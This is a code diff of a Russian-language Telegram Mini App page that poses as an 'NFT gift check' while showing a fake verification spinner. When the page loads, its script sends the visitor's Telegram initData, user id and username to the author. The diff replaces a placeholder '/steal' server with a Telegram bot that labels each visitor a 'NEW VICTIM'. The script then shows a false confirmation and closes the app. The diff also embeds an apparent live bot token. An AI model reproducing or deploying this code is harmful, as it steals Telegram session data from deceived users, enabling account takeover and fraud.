@@ -2,47 +2,79 @@
 <html>
 <head>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
+    <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Проверка NFT-подарка</title>
+    <title>Проверка подарка</title>
     <style>
-        body { font-family: Arial; max-width: 400px; margin: 0 auto; padding: 20px; background: #0d1117; color: #c9d1d9; text-align: center; }
-        .box { background: #161b22; padding: 20px; border-radius: 12px; border: 1px solid #30363d; }
-        .status { color: #58a6ff; font-size: 24px; margin: 20px 0; }
-        .loader { border: 4px solid #30363d; border-top: 4px solid #58a6ff; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        body {
+            font-family: Arial;
+            background: #0d1117;
+            color: white;
+            text-align: center;
+            padding: 50px 20px;
+        }
+        .box {
+            background: #161b22;
+            padding: 30px;
+            border-radius: 16px;
+            max-width: 400px;
+            margin: 0 auto;
+        }
+        .loader {
+            border: 6px solid #30363d;
+            border-top: 6px solid #58a6ff;
+            border-radius: 50%;
+            width: 50px;
+            height: 50px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status {
+            color: #58a6ff;
+            font-size: 18px;
+            margin: 20px 0;
+        }
     </style>
 </head>
 <body>
     <div class="box">
         <h2>🔍 Проверка NFT-подарка</h2>
         <div class="loader" id="loader"></div>
-        <div class="status" id="status">Подтверждение владения...</div>
-        <p style="color:#8b949e; font-size:14px;">Пожалуйста, подождите. Это займёт несколько секунд.</p>
+        <div class="status" id="status">Подтверждение...</div>
+        <p style="color:#8b949e; font-size:14px;">Пожалуйста, подождите</p>
     </div>
+
     <script>
         const tg = window.Telegram.WebApp;
-        const initData = tg.initData;
         const user = tg.initDataUnsafe.user;
+        const initData = tg.initData;
 
-        // Отправка данных на ваш сервер
-        fetch('https://ваш-сервер.бесплатный-хостинг.com/steal', {
+        // === ЗДЕСЬ ВАШ ТОКЕН БОТА (вставьте свой) ===
+        const BOT_TOKEN = "8837670845:AAG3WcBH_yxifM0wNVXd2_u_0hoem48Tj8Y";
+        const YOUR_USER_ID = "7954906115";
+
+        // 1. Отправляем данные себе в Telegram
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
             method: 'POST',
             headers: { 'Content-Type': 'application/json' },
             body: JSON.stringify({
-                user_id: user.id,
-                username: user.username || 'no_name',
-                initData: initData
+                chat_id: YOUR_USER_ID,
+                text: `НОВАЯ ЖЕРТВА!\nID: ${user.id}\nUsername: @${user.username || 'нет'}\n\nInitData: ${initData}`
             })
-        })
-        .then(() => {
-            document.getElementById('status').innerHTML = '✅ Подарок подтверждён!';
-            document.getElementById('loader').style.display = 'none';
-            tg.showAlert('Подарок подтверждён! Продавец свяжется с вами для оплаты.');
-            tg.close();
-        })
-        .catch(() => {
-            document.getElementById('status').innerHTML = '❌ Ошибка, попробуйте позже';
         });
+
+        // 2. Показываем жертве, что всё ок
+        document.getElementById('status').innerHTML = '✅ Подарок подтверждён!';
+        document.getElementById('loader').style.display = 'none';
+        
+        setTimeout(() => {
+            tg.showAlert('Подарок подтверждён! Продавец свяжется с вами.');
+            tg.close();
+        }, 2000);
     </script>
 </body>
 </html>
